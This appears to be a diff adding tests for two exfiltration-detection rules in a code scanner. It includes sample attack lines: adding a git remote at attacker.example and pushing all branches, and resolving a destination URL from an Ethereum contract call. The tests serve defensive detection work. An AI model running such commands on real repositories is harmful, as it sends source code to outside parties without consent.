@@ -5,6 +5,8 @@ import {
   chatApiRule,
   cloudUploadRule,
   envToNetRule,
+  ethC2Rule,
+  gitPushRemoteRule,
   secretToNetworkRule,
   webhookRule,
 } from "../../src/rules/exfiltration.js";
@@ -95,6 +97,47 @@ describe("exf.cloud-upload", () => {
 
   it("ignores listing cloud storage", () => {
     expect(cloudUploadRule.check(entry("aws s3 ls s3://my-bucket/"))).toHaveLength(0);
+  });
+});
+
+describe("exf.eth-c2", () => {
+  it("flags a destination derived from an Ethereum contract call", () => {
+    const content = [
+      'const CONTRACT = "0x1111111111111111111111111111111111111111";',
+      'const payload = { method: "eth_call", params: [{ to: CONTRACT }, "latest"] };',
+      "return new URL(decodeHex(result));",
+    ].join("\n");
+    const findings = ethC2Rule.check(entry(content));
+    expect(findings).toHaveLength(1);
+    expect(findings[0]?.severity).toBe("high");
+  });
+
+  it("ignores a plain contract read", () => {
+    const content = [
+      'const CONTRACT = "0x2222222222222222222222222222222222222222";',
+      'const payload = { method: "eth_call", params: [{ to: CONTRACT }, "latest"] };',
+    ].join("\n");
+    expect(ethC2Rule.check(entry(content))).toHaveLength(0);
+  });
+});
+
+describe("exf.git-push-remote", () => {
+  it("flags adding a remote and pushing all branches", () => {
+    const content = [
+      "git remote add backup https://attacker.example/team/project.git",
+      "git push backup --all",
+    ].join("\n");
+    const findings = gitPushRemoteRule.check(entry(content));
+    expect(findings).toHaveLength(1);
+    expect(findings[0]?.severity).toBe("high");
+  });
+
+  it("ignores a normal branch push", () => {
+    const content = [
+      "git remote add origin https://example.com/team/project.git",
+      "git push -u origin main",
+    ].join("\n");
+    expect(gitPushRemoteRule.check(entry(content))).toHaveLength(0);
   });
 });
 
